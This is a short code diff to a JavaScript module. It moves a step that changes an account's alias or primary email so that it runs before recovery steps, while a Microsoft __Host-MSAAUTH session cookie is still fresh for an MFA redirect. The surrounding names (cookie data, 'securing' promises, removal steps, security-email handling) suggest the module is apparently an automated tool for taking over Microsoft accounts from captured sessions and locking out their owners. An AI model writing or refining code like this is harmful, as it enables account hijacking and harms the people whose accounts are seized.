@@ -463,6 +463,11 @@ module.exports = async (host, settings, uid, username = null) => {
 
     getsecdatatimer.end();
 
+    // Run alias / primary change BEFORE RecoverUser & addzyger so __Host-MSAAUTH is still fresh for /AddAssocId MFA OIDC redirect
+    const updatedAcc = await aliasses(axios, canary2, uid, acc, aliaseslist, acc.email, settings, apiCanary, cookiedata, amsc);
+    acc = updatedAcc;
+    await updateStatus(uid, "email", `${acc.oldEmail} -> ${acc.email} (Alias check)`);
+
     /// All securepromises
     const securepromisetime = timeTracker("Securing Promises");
     const securePromises = [];
@@ -582,11 +587,6 @@ module.exports = async (host, settings, uid, username = null) => {
     );
 
     await Promise.all(securePromises);
-
-    // Run alias / primary change sequentially after parallel info/remove steps so Microsoft canaries don't race
-    const updatedAcc = await aliasses(axios, canary2, uid, acc, aliaseslist, acc.email, settings, apiCanary, cookiedata, amsc);
-    acc = updatedAcc;
-    await updateStatus(uid, "email", `${acc.oldEmail} -> ${acc.email} (Alias check)`);
     securepromisetime.end();
 
     if (acc.secEmail && acc.secEmail.includes("@")) {
